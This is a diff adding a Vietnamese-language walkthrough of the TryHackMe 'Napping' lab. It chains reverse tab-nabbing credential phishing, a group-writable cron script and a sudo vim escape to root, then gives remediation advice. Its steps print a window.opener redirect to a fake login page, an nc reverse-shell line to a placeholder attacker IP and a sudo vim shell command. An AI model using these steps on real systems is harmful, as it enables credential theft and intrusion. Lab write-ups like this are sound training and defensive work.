@@ -1,0 +1,144 @@
+---
+title: 'Napping'
+description: 'Một form review link dính reverse tab-nabbing đánh cắp credential admin; một script cron ghi được bởi group administrators pivot sang user khác; và một vim được sudo cho ra root.'
+date: 2026-04-01
+platform: tryhackme
+room: 'Napping'
+roomUrl: 'https://tryhackme.com/room/nappingis1337'
+difficulty: medium
+tags:
+  - 'web'
+  - 'scheduled-tasks'
+  - 'sudo'
+  - 'privesc'
+  - 'linux'
+vulnClasses:
+  - 'writable scheduled task'
+  - 'insecure sudo configuration'
+translation: done
+draft: false
+---
+
+## **TryHackMe: Napping — Reverse Tab-Nabbing đánh cắp creds admin, một cron ghi được, và sudo vim để lên root**
+
+_Một walkthrough cho phòng "Napping" của TryHackMe: một tính năng "gửi link để review" mở link bằng_ _`target="_blank"`_ _mà không có_ _`rel="noopener"`\*\*, nên một trang reverse tab-nabbing chiếm quyền tab gốc của người review và phish login của họ. Từ đó, việc thuộc group administrators cho phép ta sửa script cron của một user khác, và một_ _`vim`_ _được sudo kết thúc bằng quyền root._
+
+> Napping là máy huấn luyện được cấp phép trên TryHackMe; mọi thao tác ở đây đều thực hiện trên một mục tiêu luyện tập hợp pháp. Credential bắt được và cả hai flag được che — các giá trị `<redacted>` hoặc `THM{<redacted>}` là thật trên máy nhưng được giữ kín ở đây.
+
+---
+
+### **TL;DR — toàn bộ chuỗi**
+
+<Callout type="tldr">
+
+Đăng ký một tài khoản và tìm form **gửi link để review** render link bằng `target="_blank"` mà không có `rel="noopener"` → đó là **reverse tab-nabbing**: trang mà ta được mở có thể viết lại tab gốc của người review qua `window.opener` → trỏ nó tới một **trang login admin giả** (có panel `/admin`), chờ admin "đăng nhập lại", và **bắt credential của họ** → SSH vào với tư cách **daniel**, người thuộc group `administrators` và **ghi được** **`/home/adrian/query.py`**, một script cron chạy mỗi phút bằng adrian → thả một reverse shell để có shell dưới **adrian** (user flag) → `sudo -l` cho chạy `/usr/bin/vim` bằng root → `sudo vim -c ':!/bin/sh'` → **root**.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-ip>
+```
+
+```text
+22/tcp  OpenSSH 8.2p1
+80/tcp  Apache 2.4.41  (custom Login page, PHP)
+```
+
+Site cho đăng ký. Sau khi đăng nhập, có một form gửi URL "để review" — tức một con người (admin) sẽ mở link của bạn. `gobuster` cũng tìm ra một panel login `/admin`.
+
+### **Điểm yếu: một review link tin tưởng** **`window.opener`**
+
+Các link được gửi được render bằng `target="_blank"` mà không có `rel="noopener noreferrer"`.
+
+<Callout type="insight">
+
+Một link mở bằng `target="_blank"` nhưng thiếu `rel="noopener"` trao cho **trang mới được mở một handle sống tới tab đã mở nó**, qua `window.opener`. Vậy khi admin review link của ta, trang của ta chạy `window.opener.location = "&lt;fake login&gt;"` và **lặng lẽ điều hướng tab gốc của admin** sang một bản sao y hệt trang login `/admin`. Admin quay lại, thấy một login "hết phiên", gõ mật khẩu — và nó POST về ta. Đây là **reverse tab-nabbing**: không XSS, không injection, chỉ là một thuộc tính link bị thiếu.
+
+</Callout>
+
+### **Bước 1 — dựng các trang tab-nabbing**
+
+Hai file trên server của ta. `blog.html` là thứ ta gửi review; nó điều hướng tab _opener_ sang login giả của ta. `index.html` là bản sao trang login `/admin` thật, form post về ta:
+
+```text
+# blog.html  (the link we submit)
+<script> window.opener.location = "http://<attacker-ip>:8000/index.html"; </script>
+
+# index.html  (fake admin login; styled identically to /admin)
+<form action="/admin/login.php" method="post"> ...username/password... </form>
+```
+
+### **Bước 2 — gửi link và bắt credential**
+
+Phục vụ cả hai trang, gửi link `blog.html` vào form review, và theo dõi traffic. Khi admin review nó, tab gốc của họ lật sang login giả của ta; lần đăng nhập lại rơi vào bản bắt của ta:
+
+```text
+python3 -m http.server 8000        # (and :80 as needed)
+# submit http://<attacker-ip>:8000/blog.html for review, then sniff:
+# POST /index.html  ->  username=daniel&password=<redacted>
+```
+
+### **Bước 3 — SSH as daniel, pivot sang adrian qua một cron ghi được**
+
+Credential đánh cắp được dùng qua SSH. daniel thuộc group `administrators`, và user flag nằm trong `/home/adrian`:
+
+```text
+ssh daniel@$IP            # daniel / <redacted>
+id                        # ... groups=...,1002(administrators)
+ls -l /home/adrian/query.py
+# -rw-rw-r-- 1 adrian administrators ...   <- group-writable
+```
+
+`query.py` là một trình kiểm tra trạng thái site chạy **mỗi phút** (log `site_status.txt` của nó chứng minh) bằng adrian. Vì group administrators ghi được nó, append một reverse shell và chờ một phút:
+
+```text
+cat >> /home/adrian/query.py <<'EOF'
+import os
+os.system('rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc <attacker-ip> 4444 >/tmp/f')
+EOF
+# nc -lvnp 4444  ->  shell as adrian
+cat /home/adrian/user.txt   # THM{<redacted>}
+```
+
+### **Bước 4 — adrian → root qua sudo vim**
+
+```text
+sudo -l
+# (root) NOPASSWD: /usr/bin/vim
+sudo /usr/bin/vim -c ':!/bin/sh'
+# whoami -> root
+cat /root/root.txt   # THM{<redacted>}
+```
+
+`vim` dưới sudo là một shell escape GTFOBins kinh điển — `:!cmd` chạy một lệnh với quyền của target sudo (root).
+
+### **Mức độ ảnh hưởng**
+
+<Callout type="critical">
+
+**Cao — đánh cắp credential dẫn tới root.** Lỗ reverse tab-nabbing đánh cắp mật khẩu của administrator chỉ với một link được review (không cần tương tác nạn nhân nào ngoài việc review họ vốn phải làm), ước tính khoảng **CVSS 3.1 8.1** (`AV:N/AC:H/PR:N/UI:R/S:U/C:H/I:H/A:H`). Một script chạy cron, ghi được bởi group, sau đó cho di chuyển ngang, và `sudo vim` là root tức thì. Mỗi mắt xích là một biện pháp kiểm soát bị thiếu, không phải lỗi bộ nhớ.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Thêm** **`rel="noopener noreferrer"`** vào mọi link `target="_blank"` (trình duyệt hiện đại mặc định điều này, nhưng đừng bao giờ dựa vào), để các trang được mở không chạm được `window.opener`.
+2. **Không để script chạy cron bị group ghi được.** `query.py` chạy bằng adrian mỗi phút — một thành viên group chung sửa nó là thực thi mã tức thì dưới adrian. Đặt sở hữu `adrian:adrian`, mode `644`.
+3. **Không bao giờ cấp** **`sudo vim`** (hay less/man/awk/find): chúng đều sinh shell. Dùng một công cụ chuyên dụng, không tương tác nếu operator cần quyền cao.
+4. **Áp least privilege cho group** — quyền ghi của group `administrators` vào home của user khác chính là bước pivot.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **Một tính năng "gửi link" nghĩa là một con người sẽ mở link của bạn.** Kiểm tra `target="_blank"` thiếu `noopener` — reverse tab-nabbing biến điều đó thành phishing credential.
+- **Group membership là bề mặt tấn công.** Luôn kiểm tra `id`; một group chung ghi được script cron của người khác là di chuyển ngang.
+- **Bất cứ thứ gì chạy theo timer mà bạn sửa được là một shell.** Xác nhận nó chạy (log trạng thái) trước khi chờ.
+- **Kiểm tra** **`sudo -l`** **trước.** Một entry GTFOBins (`vim`) làm sụp cả phần privesc.
+
+Cảm ơn bạn đã đọc. Napping là một câu chuyện client-side-to-root: một `rel="noopener"` bị thiếu đánh cắp mật khẩu admin, một cron ghi được đưa bạn đi ngang, và `sudo vim` đánh thức bạn dậy với quyền root.
